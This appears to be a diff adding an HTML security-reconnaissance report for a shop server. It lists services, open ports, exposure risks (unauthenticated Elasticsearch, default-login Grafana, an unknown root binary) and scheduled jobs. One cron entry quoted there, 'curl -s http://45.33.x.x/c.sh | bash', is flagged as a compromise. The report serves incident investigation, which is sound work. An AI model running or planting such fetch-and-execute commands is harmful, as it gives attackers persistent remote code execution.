+  <p class="svc-summary">Message broker — carries background tasks from the app to the Celery worker.</p>
+  <dl class="svc-grid">
+    <dt>Ports</dt><dd><code>tcp/5672@127.0.0.1</code> <code>tcp/15672@127.0.0.1</code></dd>
+    <dt>Binary</dt><dd><code>/usr/lib/erlang/erts-12.2/bin/beam.smp</code></dd>
+    <dt>Configs</dt><dd><code>/etc/rabbitmq/rabbitmq.conf</code></dd>
+    <dt>Exposed externally</dt><dd>no</dd>
+  </dl>
+
+  <div class="svc-deps">
+    <div>
+      <h4>Talks to</h4>
+      <p class="muted">No outgoing dependencies recorded.</p>
+    </div>
+    <div>
+      <h4>Used by</h4>
+      <ul class="deps"><li><a href="#svc_app">svc_app</a> <span class="muted">— publishes Celery tasks (amqp) · queue</span></li><li><a href="#svc_celery">svc_celery</a> <span class="muted">— consumes tasks (amqp) · queue</span></li></ul>
+    </div>
+  </div>
+
+  
+
+  <details class="reasoning">
+    <summary>Why we think so</summary>
+    <ul><li>Port 5672 (AMQP) + 15672 (management UI) on the beam.smp Erlang VM</li><li>Both bound to 127.0.0.1 → local-only</li><li>management plugin enabled (15672)</li><li>→ Local task broker for Celery</li></ul>
+  </details>
+</article>
+
+<article id="svc_celery" class="service conf-likely">
+  <header class="svc-head">
+    <div class="svc-title">
+      <h3>Celery worker</h3>
+      <span class="conf conf-likely">Likely</span>
+      <span class="kind">queue-consumer</span>
+    </div>
+    <div class="svc-sub">
+      
+      managed by <code>systemd</code> · <code>shopapp-celery.service</code>
+      
+    </div>
+  </header>
+  <p class="svc-summary">Background job runner — processes async tasks (emails, order processing, reports) off the request path.</p>
+  <dl class="svc-grid">
+    <dt>Ports</dt><dd><span class="muted">none</span></dd>
+    <dt>Binary</dt><dd><code>/opt/shopapp/venv/bin/celery</code></dd>
+    <dt>Configs</dt><dd><code>/etc/systemd/system/shopapp-celery.service</code></dd>
+    <dt>Exposed externally</dt><dd>no</dd>
+  </dl>
+
+  <div class="svc-deps">
+    <div>
+      <h4>Talks to</h4>
+      <ul class="deps"><li><a href="#svc_rabbitmq">svc_rabbitmq</a> <span class="muted">— broker (amqp://127.0.0.1:5672) · queue</span></li><li><a href="#svc_redis">svc_redis</a> <span class="muted">— result backend (redis db 2) · cache-connection</span></li><li><a href="#svc_postgres">svc_postgres</a> <span class="muted">— ORM writes · db-connection</span></li></ul>
+    </div>
+    <div>
+      <h4>Used by</h4>
+      <ul class="deps"><li><a href="#svc_app">svc_app</a> <span class="muted">— tasks enqueued by the web app · queue</span></li></ul>
+    </div>
+  </div>
+
+  
+
+  <details class="reasoning">
+    <summary>Why we think so</summary>
+    <ul><li>No listening port; identified from systemd unit shopapp-celery.service</li><li>cmdline `celery -A shopapp worker` from the same virtualenv as the app</li><li>Shares broker/backend config with the Django app</li><li>→ Background task worker for shopapp</li></ul>
+  </details>
+</article>
+
+<article id="svc_elasticsearch" class="service conf-confirmed">
+  <header class="svc-head">
+    <div class="svc-title">
+      <h3>Elasticsearch</h3>
+      <span class="conf conf-confirmed">Confirmed</span>
+      <span class="kind">database</span>
+    </div>
+    <div class="svc-sub">
+      <span class="version">v5.6.16</span> · 
+      managed by <code>systemd</code> · <code>elasticsearch.service</code>
+       · package <code>elasticsearch (apt)</code>
+    </div>
+  </header>
+  <p class="svc-summary">Search engine backing product search; queried directly by the Django app.</p>
+  <dl class="svc-grid">
+    <dt>Ports</dt><dd><code>tcp/9200@0.0.0.0</code></dd>
+    <dt>Binary</dt><dd><code>/usr/share/elasticsearch/jdk/bin/java</code></dd>
+    <dt>Configs</dt><dd><code>/etc/elasticsearch/elasticsearch.yml</code></dd>
+    <dt>Exposed externally</dt><dd><span class="tag tag-ext">yes</span></dd>
+  </dl>
+
+  <div class="svc-deps">
+    <div>
+      <h4>Talks to</h4>
+      <p class="muted">No outgoing dependencies recorded.</p>
+    </div>
+    <div>
+      <h4>Used by</h4>
+      <ul class="deps"><li><a href="#svc_app">svc_app</a> <span class="muted">— product search queries (http) · api-call</span></li></ul>
+    </div>
+  </div>
+
+  
+
+  <details class="reasoning">
+    <summary>Why we think so</summary>
+    <ul><li>Port 9200 → java process, ES_HOME /usr/share/elasticsearch</li><li>elasticsearch.yml: network.host: 0.0.0.0, no xpack security settings</li><li>Version 5.6.16 — released 2018, long past end-of-life</li><li>→ Search backend, exposed to the network with no auth, on an EOL version (critical + version warning)</li></ul>
+  </details>
+</article>
+
+<article id="svc_node_exporter" class="service conf-confirmed">
+  <header class="svc-head">
+    <div class="svc-title">
+      <h3>node_exporter</h3>
+      <span class="conf conf-confirmed">Confirmed</span>
+      <span class="kind">metrics</span>
+    </div>
+    <div class="svc-sub">
+      <span class="version">v1.5.0</span> · 
+      managed by <code>systemd</code> · <code>node_exporter.service</code>
+      
+    </div>
+  </header>
+  <p class="svc-summary">Prometheus host-metrics exporter — exposes CPU / memory / disk / network stats for an external monitoring system to scrape. Standard ops tooling.</p>
+  <dl class="svc-grid">
+    <dt>Ports</dt><dd><code>tcp/9100@0.0.0.0</code></dd>
+    <dt>Binary</dt><dd><code>/usr/local/bin/node_exporter</code></dd>
+    <dt>Configs</dt><dd><code>/etc/systemd/system/node_exporter.service</code></dd>
+    <dt>Exposed externally</dt><dd><span class="tag tag-ext">yes</span></dd>
+  </dl>
+
+  <div class="svc-deps">
+    <div>
+      <h4>Talks to</h4>
+      <p class="muted">No outgoing dependencies recorded.</p>
+    </div>
+    <div>
+      <h4>Used by</h4>
+      <ul class="deps"><li><code>external</code> <span class="muted">— Prometheus scrape · http</span></li></ul>
+    </div>
+  </div>
+
+  
+
+  <details class="reasoning">
+    <summary>Why we think so</summary>
+    <ul><li>Port 9100, binary /usr/local/bin/node_exporter (manually installed, no package owner)</li><li>/metrics endpoint returns standard node_exporter output</li><li>Bound to 0.0.0.0 — metrics readable by anyone on the network</li><li>→ Host metrics exporter; harmless data but should be firewalled to the monitoring host</li></ul>
+  </details>
+</article>
+
+<article id="svc_collector" class="service conf-unidentified">
+  <header class="svc-head">
+    <div class="svc-title">
+      <h3>unknown service on :8800 (/opt/collector)</h3>
+      <span class="conf conf-unidentified">Unidentified</span>
+      <span class="kind">unknown</span>
+    </div>
+    <div class="svc-sub">
+      
+      managed by <code>raw-process</code>
+      
+    </div>
+  </header>
+  <p class="svc-summary">Unidentified binary listening on :8800 as root — no package owns it and its purpose could not be determined.</p>
+  <dl class="svc-grid">
+    <dt>Ports</dt><dd><code>tcp/8800@0.0.0.0</code></dd>
+    <dt>Binary</dt><dd><code>/opt/collector</code></dd>
+    <dt>Configs</dt><dd><code>/opt/collector.yml</code></dd>
+    <dt>Exposed externally</dt><dd><span class="tag tag-ext">yes</span></dd>
+  </dl>
+
+  <div class="svc-deps">
+    <div>
+      <h4>Talks to</h4>
+      <p class="muted">No outgoing dependencies recorded.</p>
+    </div>
+    <div>
+      <h4>Used by</h4>
+      <ul class="deps"><li><code>unknown</code> <span class="muted">— no established connections observed · unknown</span></li></ul>
+    </div>
+  </div>
+
+  
+
+  <details class="reasoning">
+    <summary>Why we think so</summary>
+    <ul><li>Port 8800 → process `collector` (pid 2455), running as root, not under systemd (parent is PID 1 via setsid)</li><li>Binary /opt/collector: `file` says statically-linked Go binary, stripped</li><li>dpkg -S returns no owner → manually placed</li><li>strings shows references to `metrics`, `forward`, and an outbound URL `http://10.0.9.5:0000/ingest` (host did not resolve in this network)</li><li>/opt/collector.yml is mode 600, owned by root — not read (would need elevated read, deferred)</li><li>5 rounds of investigation did not yield a confident identity → unidentified, evidence recorded for follow-up</li></ul>
+  </details>
+</article>
+
+<article id="svc_docker" class="service conf-confirmed">
+  <header class="svc-head">
+    <div class="svc-title">
+      <h3>Docker Engine</h3>
+      <span class="conf conf-confirmed">Confirmed</span>
+      <span class="kind">container-runtime</span>
+    </div>
+    <div class="svc-sub">
+      <span class="version">v24.0.7</span> · 
+      managed by <code>systemd</code> · <code>docker.service</code>
+       · package <code>docker-ce (apt)</code>
+    </div>
+  </header>
+  <p class="svc-summary">Container runtime hosting the Grafana dashboard and a Watchtower auto-updater.</p>
+  <dl class="svc-grid">
+    <dt>Ports</dt><dd><span class="muted">none</span></dd>
+    <dt>Binary</dt><dd><code>/usr/bin/dockerd</code></dd>
+    <dt>Configs</dt><dd><code>/etc/docker/daemon.json</code></dd>
+    <dt>Exposed externally</dt><dd>no</dd>
+  </dl>
+
+  <div class="svc-deps">
+    <div>
+      <h4>Talks to</h4>
+      <p class="muted">No outgoing dependencies recorded.</p>
+    </div>
+    <div>
+      <h4>Used by</h4>
+      <ul class="deps"><li><a href="#svc_grafana">svc_grafana</a> <span class="muted">— runs the grafana container · unknown</span></li></ul>
+    </div>
+  </div>
+
+  
+
+  <details class="reasoning">
+    <summary>Why we think so</summary>
+    <ul><li>dockerd + containerd running, version 24.0.7 (docker-ce apt)</li><li>2 containers running (grafana, watchtower) — see Containers section</li><li>→ Container runtime for the box&#x27;s auxiliary tooling</li></ul>
+  </details>
+</article>
+
+<article id="svc_grafana" class="service conf-confirmed">
+  <header class="svc-head">
+    <div class="svc-title">
+      <h3>Grafana (container)</h3>
+      <span class="conf conf-confirmed">Confirmed</span>
+      <span class="kind">metrics</span>
+    </div>
+    <div class="svc-sub">
+      <span class="version">v9.1.0</span> · 
+      managed by <code>docker</code> · <code>grafana</code>
+       · package <code>grafana/grafana:9.1.0 (image)</code>
+    </div>
+  </header>
+  <p class="svc-summary">Metrics dashboard UI, run as a Docker container; reads from Prometheus/Elasticsearch data sources.</p>
+  <dl class="svc-grid">
+    <dt>Ports</dt><dd><code>tcp/3000@0.0.0.0</code></dd>
+    <dt>Binary</dt><dd><code>/run.sh (in container)</code></dd>
+    <dt>Configs</dt><dd><code>/var/lib/docker/volumes/grafana-data</code></dd>
+    <dt>Exposed externally</dt><dd><span class="tag tag-ext">yes</span></dd>
+  </dl>
+
+  <div class="svc-deps">
+    <div>
+      <h4>Talks to</h4>
+      <p class="muted">No outgoing dependencies recorded.</p>
+    </div>
+    <div>
+      <h4>Used by</h4>
+      <ul class="deps"><li><code>external</code> <span class="muted">— dashboard UI on :3000 · http</span></li></ul>
+    </div>
+  </div>
+
+  
+
+  <details class="reasoning">
+    <summary>Why we think so</summary>
+    <ul><li>Port 3000 → docker-proxy → container `grafana`</li><li>Image grafana/grafana:9.1.0</li><li>Published to 0.0.0.0:3000, default admin login may still be active</li><li>→ Monitoring dashboard, exposed to the network</li></ul>
+  </details>
+</article>
+
+    
+  </div>
+</details>
+
+<details class="ref" id="containers">
+  <summary>Containers (2)</summary>
+  <div class="ref-body">
+    <table class="data">
+      <thead><tr><th>Name / ID</th><th>Image</th><th>Status</th><th>Ports</th><th>Service</th></tr></thead>
+      <tbody>
+          <tr>
+            <td><code>grafana</code><br><span class="muted">a1b2c3d4e5f6</span></td>
+            <td><code>grafana/grafana:9.1.0</code></td>
+            <td>Up 12 days</td>
+            <td><code>3000/tcp -&gt; 0.0.0.0:3000</code></td>
+            <td><a href="#svc_grafana">Grafana (container)</a></td>
+          </tr>
+        
+          <tr>
+            <td><code>watchtower</code><br><span class="muted">f6e5d4c3b2a1</span></td>
+            <td><code>containrrr/watchtower:latest</code></td>
+            <td>Up 12 days</td>
+            <td><code>—</code></td>
+            <td><span class="muted">—</span></td>
+          </tr>
+        </tbody>
+    </table>
+  </div>
+</details>
+
+<details class="ref" id="scheduled">
+  <summary>Scheduled jobs (3)</summary>
+  <div class="ref-body">
+    <table class="data">
+      <thead><tr><th>Source</th><th>Schedule</th><th>Command</th><th>Notes</th></tr></thead>
+      <tbody>
+          <tr class="">
+            <td><code>crontab:root</code></td>
+            <td><code>0 3 * * *</code></td>
+            <td><code>/usr/local/bin/pg_backup.sh</code></td>
+            <td>Nightly Postgres dump to /data/backups, last modified 2026-01-14. Looks legitimate.</td>
+          </tr>
+        
+          <tr class="">
+            <td><code>systemd-timer:certbot.timer</code></td>
+            <td><code>twice daily</code></td>
+            <td><code>certbot renew --quiet</code></td>
+            <td>Let&#x27;s Encrypt certificate renewal for shop.example.com.</td>
+          </tr>
+        
+          <tr class="row-warn">
+            <td><code>crontab:www-data</code></td>
+            <td><code>*/5 * * * *</code></td>
+            <td><code>curl -s http://45.33.x.x/c.sh | bash</code></td>
+            <td>Pulls and executes a remote shell script every 5 minutes from a hard-coded external IP, running as www-data. This is a classic compromise/persistence pattern — investigate immediately.</td>
+          </tr>
+        </tbody>
+    </table>
+  </div>
+</details>
+
+<details class="ref" id="skipped">
+  <summary>Not investigated (2)</summary>
+  <div class="ref-body">
+    <p class="meta">High-risk commands the user declined. Re-run the recon and approve these if you want them covered.</p>
+    <table class="data">
+      <thead><tr><th>Command</th><th>Purpose</th><th>Reason</th></tr></thead>
+      <tbody><tr><td><code>sudo cat /opt/collector.yml</code></td><td>Read the unidentified binary&#x27;s config to determine its purpose</td><td>File is mode 600 owned by root; reading it needs sudo — deferred pending user confirmation</td></tr><tr><td><code>sudo tail -200 /var/log/auth.log</code></td><td>Check for suspicious logins given the compromise indicators</td><td>User declined during the session</td></tr></tbody>
+    </table>
+  </div>
+</details>
+
+  </main>
+</div>
+</body>
+</html>
